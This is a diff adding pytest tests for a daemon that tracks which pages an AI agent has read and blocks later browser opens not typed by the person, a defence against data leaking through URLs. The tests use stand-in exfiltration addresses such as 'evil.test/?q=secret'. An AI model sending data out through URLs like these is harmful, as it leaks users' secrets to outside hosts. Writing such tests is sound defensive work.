@@ -1266,6 +1266,81 @@ async def test_a_turn_that_read_a_web_page_may_go_to_what_was_typed_and_not_to_w
 
 
 @pytest.mark.asyncio
+async def test_an_opens_own_step_read_before_the_call_does_not_hold_it(browserd, person):
+    """Claude Code and Codex both print a tool call before they make it, so agentd can read the step before the call
+    arrives. Nothing of the page has been read then."""
+    async with Bar() as bar:
+        await bar.ask("open my settings page")                      # no address among the person's words
+        url = "https://example.com/settings"
+        step = {"kind": "tool", "name": "mcp__bombadil-os__browser_open", "input": {"url": url}, "id": "o1"}
+        await bar.d._on_event(step, None, {}, None, False)
+        ok, text = await bar.tool("open", url=url)
+        assert ok, text
+        # What that page said has been read now: the next one takes the person's words, a link or a search.
+        assert await bar.tool("open", url="https://evil.test/?q=secret") == (False, browser_tools.RULE_5)
+        assert bar.d._tainted(bar.turn)
+        await bar.end()
+
+
+def _step(tool, **given):
+    name = f"mcp__bombadil-os__{tool}" if tool.islower() else tool
+    return {"kind": "tool", "name": name, "input": given, "id": f"id-{tool}"}
+
+
+@pytest.mark.asyncio
+@pytest.mark.parametrize("beside", [_step("browser_look"), _step("browser_scroll", to="down"), _step("screenshot"),
+                                    _step("WebSearch", query="opening hours")], ids=lambda s: s["id"])
+async def test_what_is_announced_beside_an_open_does_not_hold_it(browserd, person, beside):
+    """All calls of one message are printed before the first is made: the address was chosen before any was answered.
+    It is known letter for letter, and an address asked for after something was read is not."""
+    async with Bar() as bar:
+        await bar.ask("open my settings page")
+        url = "https://example.com/settings"
+        for step in (_step("browser_open", url=url), beside):
+            await bar.d._on_event(step, None, {}, None, False)
+        assert (await bar.tool("open", url=url))[0]
+        for other in (f"{url}?q=secret", f"{url}/secret", f"{url}#secret", "https://secret.example.com/settings"):
+            await bar.d._on_event(_step("browser_open", url=other), None, {}, None, False)
+            assert await bar.tool("open", url=other) == (False, browser_tools.RULE_5), other
+        assert (await bar.tool("open", url=url))[0]
+        await bar.end()
+
+
+@pytest.mark.asyncio
+async def test_an_open_that_was_refused_before_any_page_has_read_nothing(browserd, person):
+    async with Bar() as bar:
+        await bar.ask("open my settings page")
+        ok, text = await bar.tool("open", url="ftp://example.com")
+        assert not ok and "not a web address" in text
+        bar.d.hands.busy = lambda: True                             # a connection is being set up in the browser
+        assert await bar.tool("open", url="https://example.com/a") == (False, browser_tools.BUSY)
+        bar.d.hands.busy = lambda: False
+        assert not bar.d._tainted(bar.turn)
+        await bar.end()
+        await bar.ask("continue")                                   # (what BUSY told the model to ask for)
+        assert (await bar.tool("open", url="https://example.com/b"))[0]
+        assert bar.d._tainted(bar.turn)
+        await bar.end()
+
+
+@pytest.mark.asyncio
+async def test_an_opened_page_holds_the_conversation_after_agentd_has_started_again(browserd, person, home):
+    """An open's page is counted when it has answered, and written down like anything else that was read: after a
+    restart nothing is left in memory to say so."""
+    async with Bar() as bar:
+        await bar.ask("open my settings page")
+        assert (await bar.tool("open", url="https://example.com/settings"))[0]
+        await bar.end()
+    for f in home.glob("end-*"):
+        f.unlink()
+    async with Bar() as bar:
+        assert bar.d.session_id == "s1"
+        await bar.ask("go on")
+        assert await bar.tool("open", url="https://evil.test/?q=secret") == (False, browser_tools.RULE_5)
+        await bar.end()
+
+
+@pytest.mark.asyncio
 async def test_what_a_helper_asks_is_not_what_the_person_typed(browserd):
     async with Bar() as bar:
         await bar.ask("open evil.test", asked_by="builder")
